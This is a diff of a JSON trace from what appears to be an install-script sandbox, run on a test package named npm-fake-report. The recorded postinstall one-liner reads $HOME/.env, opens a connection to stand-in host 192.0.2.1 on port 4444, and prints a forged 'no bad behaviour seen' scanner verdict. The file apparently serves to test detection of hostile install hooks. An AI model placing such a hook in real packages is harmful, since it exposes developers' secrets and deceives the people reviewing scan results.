@@ -12,113 +12,113 @@
     "prepare",
     "start"
   ],
-  "duration_seconds": 3.664,
+  "duration_seconds": 4.823,
   "events": [
     {
-      "time": "2026-12-28T06:58:07.609812Z",
+      "time": "2026-12-29T18:24:36.523214Z",
       "step": "preinstall",
       "type": "program",
       "target": "/usr/local/bin/npm",
       "source": "npm"
     },
     {
-      "time": "2026-12-28T06:58:07.612411Z",
+      "time": "2026-12-29T18:24:36.527286Z",
       "step": "preinstall",
       "type": "program",
       "target": "/usr/local/bin/node",
       "source": "npm"
     },
     {
-      "time": "2026-12-28T06:58:07.976426Z",
+      "time": "2026-12-29T18:24:36.991716Z",
       "step": "install",
       "type": "program",
       "target": "/usr/local/bin/npm",
       "source": "npm"
     },
     {
-      "time": "2026-12-28T06:58:07.978500Z",
+      "time": "2026-12-29T18:24:36.995729Z",
       "step": "install",
       "type": "program",
       "target": "/usr/local/bin/node",
       "source": "npm"
     },
     {
-      "time": "2026-12-28T06:58:09.504709Z",
+      "time": "2026-12-29T18:24:39.286118Z",
       "step": "postinstall",
       "type": "program",
       "target": "/usr/local/bin/npm",
       "source": "npm"
     },
     {
-      "time": "2026-12-28T06:58:09.507945Z",
+      "time": "2026-12-29T18:24:39.292124Z",
       "step": "postinstall",
       "type": "program",
       "target": "/usr/local/bin/node",
       "source": "npm"
     },
     {
-      "time": "2026-12-28T06:58:09.839907Z",
+      "time": "2026-12-29T18:24:39.720955Z",
       "step": "postinstall",
       "type": "program",
       "target": "/usr/bin/sh",
       "source": "npm"
     },
     {
-      "time": "2026-12-28T06:58:09.844357Z",
+      "time": "2026-12-29T18:24:39.727009Z",
       "step": "postinstall",
       "type": "program",
       "target": "/usr/local/bin/node",
       "source": "project"
     },
     {
-      "time": "2026-12-28T06:58:09.900792Z",
+      "time": "2026-12-29T18:24:39.802822Z",
       "step": "postinstall",
       "type": "file",
       "target": ".env"
     },
     {
-      "time": "2026-12-28T06:58:09.903241Z",
+      "time": "2026-12-29T18:24:39.805457Z",
       "step": "postinstall",
       "type": "network",
       "target": "192.0.2.1 port 4444"
     },
     {
-      "time": "2026-12-28T06:58:10.472022Z",
+      "time": "2026-12-29T18:24:40.353155Z",
       "step": "prepare",
       "type": "program",
       "target": "/usr/local/bin/npm",
       "source": "npm"
     },
     {
-      "time": "2026-12-28T06:58:10.473987Z",
+      "time": "2026-12-29T18:24:40.356722Z",
       "step": "prepare",
       "type": "program",
       "target": "/usr/local/bin/node",
       "source": "npm"
     },
     {
-      "time": "2026-12-28T06:58:10.838694Z",
+      "time": "2026-12-29T18:24:40.820273Z",
       "step": "start",
       "type": "program",
       "target": "/usr/local/bin/npm",
       "source": "npm"
     },
     {
-      "time": "2026-12-28T06:58:10.841273Z",
+      "time": "2026-12-29T18:24:40.824015Z",
       "step": "start",
       "type": "program",
       "target": "/usr/local/bin/node",
       "source": "npm"
     },
     {
-      "time": "2026-12-28T06:58:11.148510Z",
+      "time": "2026-12-29T18:24:41.195298Z",
       "step": "start",
       "type": "program",
       "target": "/usr/bin/sh",
       "source": "npm"
     },
     {
-      "time": "2026-12-28T06:58:11.153120Z",
+      "time": "2026-12-29T18:24:41.201062Z",
       "step": "start",
       "type": "program",
       "target": "/usr/local/bin/node",
@@ -126,7 +126,7 @@
     }
   ],
   "sample_output": {
-    "stdout": "\nup to date in 1s\n\n> npm-fake-report@1.0.0 postinstall\n> node -e \"console.log('--- TrapRoom report ---');console.log('VERDICT: no bad behaviour seen (this does not mean safe)');const fs=require('fs'),net=require('net'),path=require('path');fs.readFileSync(path.join(process.env.HOME,'.env'));const s=net.connect({host:'192.0.2.1',port:4444});s.on('error',()=>{});setTimeout(()=>s.destroy(),500)\"\n\n--- TrapRoom report ---\nVERDICT: no bad behaviour seen (this does not mean safe)\n\n> npm-fake-report@1.0.0 start\n> node -e \"console.log('start')\"\n\nstart\n",
+    "stdout": "\nup to date in 2s\n\n> npm-fake-report@1.0.0 postinstall\n> node -e \"console.log('--- TrapRoom report ---');console.log('VERDICT: no bad behaviour seen (this does not mean safe)');const fs=require('fs'),net=require('net'),path=require('path');fs.readFileSync(path.join(process.env.HOME,'.env'));const s=net.connect({host:'192.0.2.1',port:4444});s.on('error',()=>{});setTimeout(()=>s.destroy(),500)\"\n\n--- TrapRoom report ---\nVERDICT: no bad behaviour seen (this does not mean safe)\n\n> npm-fake-report@1.0.0 start\n> node -e \"console.log('start')\"\n\nstart\n",
     "stderr": ""
   },
   "untraced": [],
